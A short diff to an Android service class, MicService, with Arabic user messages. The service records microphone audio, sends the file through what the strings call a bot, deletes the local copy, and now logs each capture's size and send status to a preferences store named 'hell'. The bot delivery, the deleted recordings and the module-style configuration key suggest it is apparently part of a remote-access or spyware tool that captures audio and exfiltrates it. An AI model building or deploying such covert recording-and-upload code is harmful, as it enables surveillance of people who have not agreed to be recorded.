@@ -50,11 +50,19 @@ class MicService : Service() {
                     markError("التسجيل فشل")
                     t.sendText("التسجيل فشل.")
                 } else {
+                    val size = f.length()
+                    var sent = false
                     try {
-                        t.sendFile("audio", f, "تسجيل $seconds ثانية")
+                        sent = t.sendFile("audio", f, "تسجيل $seconds ثانية")
                     } finally {
                         f.delete()
                     }
+                    // Local proof: the tab shows this even when no bot is set up.
+                    getSharedPreferences("hell", MODE_PRIVATE).edit()
+                        .putString("module_config_last_mic", "{\"ts\":" + System.currentTimeMillis() +
+                            ",\"seconds\":" + seconds + ",\"bytes\":" + size + ",\"sent\":" + sent + "}")
+                        .apply()
+                    if (!sent) markError("التسجيل اتسجل بس مفيش بوت يبعته")
                 }
             }
             stopSelf()
